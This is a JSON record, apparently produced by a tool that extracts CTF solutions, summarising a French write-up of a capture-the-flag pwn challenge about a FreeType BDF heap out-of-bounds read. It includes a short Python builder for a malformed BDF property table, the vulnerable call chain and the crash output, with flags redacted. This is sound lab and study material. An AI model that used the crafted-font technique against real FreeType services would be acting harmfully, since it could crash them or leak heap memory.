@@ -1,0 +1,236 @@
+{
+  "id": "dazbot13-boopt-ctf-writeups-0bdddb56c8e0",
+  "technique_id": "TECH-37BDB7D34AE02AC6",
+  "name": "VULN#006 — FreeType BDF OOB Read",
+  "category": "pwn",
+  "schema_category": "pwn",
+  "subcategory": "buffer_overflow",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Un service d'inspection de polices charge le fichier de font envoyé par le client et en lit une métadonnée. Il est construit sur FreeType, la bibliothèque open-source de rendu de polices utilisée par Android, iOS (via CoreText), Chrome, et de nombreuses applications. Protocole : envoyer un préfixe de 4 octets big-endian indiquant la taille, suivi des octets bruts du fichier de police. Le service répond avec le résultat de l'inspection.",
+  "concept": "Un service d'inspection de polices charge le fichier de font envoyé par le client et en lit une métadonnée. Il est construit sur FreeType, la bibliothèque open-source de rendu de polices utilisée par Android, iOS (via CoreText), Chrome, et de nombreuses applications. Protocole : envoyer un préfixe de 4 octets big-endian indiquant la taille, suivi des octets bruts du fichier de police. Le service répond avec le résultat de l'inspection.",
+  "objective": "Reproduce the documented solution for VULN#006 — FreeType BDF OOB Read and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "1. Génération de la table BDF malveillante",
+    "4. Résultat",
+    "Flux de la vulnérabilité",
+    "Flag"
+  ],
+  "flag_method": {
+    "method": "Write-up par k1lls3vr4q — BUG|PWN CTF · VULN#006.*",
+    "location": "Flag",
+    "format": "<REDACTED_FLAG>"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "DazBot13-boopt/ctf-writeups",
+    "url": "https://github.com/DazBot13-boopt/ctf-writeups/blob/71fa81a37e3725bc3e52100f0353e77d5884b185/vuln-research/vuln006-freetype-bdf.md",
+    "author": "DazBot13-boopt",
+    "license": "not stated",
+    "path": "vuln-research/vuln006-freetype-bdf.md",
+    "commit": "71fa81a37e3725bc3e52100f0353e77d5884b185",
+    "retrieved_at": "2026-11-26T17:06:27.416023+00:00",
+    "content_sha256": "283ab5db50075742d44b21dcd50c88e7b9344804e0696ddb9a9d0b6e1059d49a",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "2a269cd28e1034fc47018d0e3ff492f90817ee9e74100d33bae3ddf722f02bfe",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/DazBot13-boopt/ctf-writeups/blob/71fa81a37e3725bc3e52100f0353e77d5884b185/vuln-research/vuln006-freetype-bdf.md"
+    ],
+    "validation_runs": [
+      {
+        "run_id": "sol_20261126_131829_6329191d",
+        "step_id": "1-g-n-ration-de-la-table-bdf-malveillante",
+        "exit_code": 0,
+        "timed_out": false,
+        "network": "none",
+        "duration_ms": 194,
+        "at": "2026-11-26T18:18:29Z"
+      }
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/DazBot13-boopt/ctf-writeups/blob/71fa81a37e3725bc3e52100f0353e77d5884b185/vuln-research/vuln006-freetype-bdf.md"
+  ],
+  "source_repository": "DazBot13-boopt/ctf-writeups",
+  "author": "DazBot13-boopt",
+  "license": "not stated",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Batch smoke test 20261126-181714: python3 step '1-g-n-ration-de-la-table-bdf-malveillante' executed in ctf-hunter-solver, network=none, read-only, exit=0 (194 ms). Mode: import_only. Runtime smoke test only; not a full challenge reproduction.",
+    "evidence": "exit=0; duration_ms=194; stdout_bytes=0; stderr_bytes=0; mode=import_only",
+    "updated_at": "2026-11-26T18:18:29Z"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Batch smoke test 20261126-181714: python3 step '1-g-n-ration-de-la-table-bdf-malveillante' executed in ctf-hunter-solver, network=none, read-only, exit=0 (194 ms). Mode: import_only. Runtime smoke test only; not a full challenge reproduction.",
+  "when": {
+    "signals": [
+      "VULN#006 — FreeType BDF OOB Read",
+      "general",
+      "Unknown"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "1-g-n-ration-de-la-table-bdf-malveillante",
+      "phase": "analysis",
+      "title": "1. Génération de la table BDF malveillante",
+      "action": "Le value est calculé pour pointer 2 octets avant la fin du bloc de strings, forçant ft_memchr à scanner au-delà des limites.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import struct\n\ndef build_bdf(pad=60):\n    strings = b\"FOO\\x00\" + b\"A\" * pad\n    strings_off, name_off, typ = 22, 0, 0x10\n    value = len(strings) - 2\n    hdr = struct.pack(\">HHI\", 0x0001, 1, strings_off)\n    strike = struct.pack(\">HH\", 16, 1)\n    entry = struct.pack(\">I\", name_off) + struct.pack(\">H\", typ) + struct.pack(\">I\", value)\n    return hdr + strike + entry + strings",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "4. Résultat",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-r-sultat",
+      "phase": "analysis",
+      "title": "4. Résultat",
+      "action": "Le service détecte le crash (via ASan ou un mécanisme similaire) et retourne le flag.\n\nDocumented artifact:\nstatus: crash confirmed (heap-buffer-overflow in embedded BDF property lookup)\nFLAG: <REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flux de la vulnérabilité",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "flux-de-la-vuln-rabilit",
+      "phase": "analysis",
+      "title": "Flux de la vulnérabilité",
+      "action": "Quand value ≈ strings_len, le troisième argument est très petit (1-2 octets). Si le NUL n'est pas trouvé dans cette fenêtre, ft_memchr continue à lire dans la mémoire heap adjacente → heap-buffer-overflow read.\n\nDocumented artifact:\nFT_Open_Face()\n  → tt_face_load_bdf_props()\n    → ft_property_string_list()\n      → ft_memchr(strings + value, '\\0', strings_len - value)",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flag",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "flag",
+      "phase": "flag_recovery",
+      "title": "Flag",
+      "action": "Write-up par k1lls3vr4q — BUG|PWN CTF · VULN#006.*\n\nDocumented artifact:\n<REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "1-g-n-ration-de-la-table-bdf-malveillante",
+      "phase": "analysis",
+      "title": "1. Génération de la table BDF malveillante",
+      "action": "Le value est calculé pour pointer 2 octets avant la fin du bloc de strings, forçant ft_memchr à scanner au-delà des limites.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import struct\n\ndef build_bdf(pad=60):\n    strings = b\"FOO\\x00\" + b\"A\" * pad\n    strings_off, name_off, typ = 22, 0, 0x10\n    value = len(strings) - 2\n    hdr = struct.pack(\">HHI\", 0x0001, 1, strings_off)\n    strike = struct.pack(\">HH\", 16, 1)\n    entry = struct.pack(\">I\", name_off) + struct.pack(\">H\", typ) + struct.pack(\">I\", value)\n    return hdr + strike + entry + strings",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "4. Résultat",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-r-sultat",
+      "phase": "analysis",
+      "title": "4. Résultat",
+      "action": "Le service détecte le crash (via ASan ou un mécanisme similaire) et retourne le flag.\n\nDocumented artifact:\nstatus: crash confirmed (heap-buffer-overflow in embedded BDF property lookup)\nFLAG: <REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flux de la vulnérabilité",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "flux-de-la-vuln-rabilit",
+      "phase": "analysis",
+      "title": "Flux de la vulnérabilité",
+      "action": "Quand value ≈ strings_len, le troisième argument est très petit (1-2 octets). Si le NUL n'est pas trouvé dans cette fenêtre, ft_memchr continue à lire dans la mémoire heap adjacente → heap-buffer-overflow read.\n\nDocumented artifact:\nFT_Open_Face()\n  → tt_face_load_bdf_props()\n    → ft_property_string_list()\n      → ft_memchr(strings + value, '\\0', strings_len - value)",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flag",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "flag",
+      "phase": "flag_recovery",
+      "title": "Flag",
+      "action": "Write-up par k1lls3vr4q — BUG|PWN CTF · VULN#006.*\n\nDocumented artifact:\n<REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "strings",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 1,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T17:06:28.149093+00:00",
+  "updated_at": "2026-11-29T12:14:24+00:00"
+}
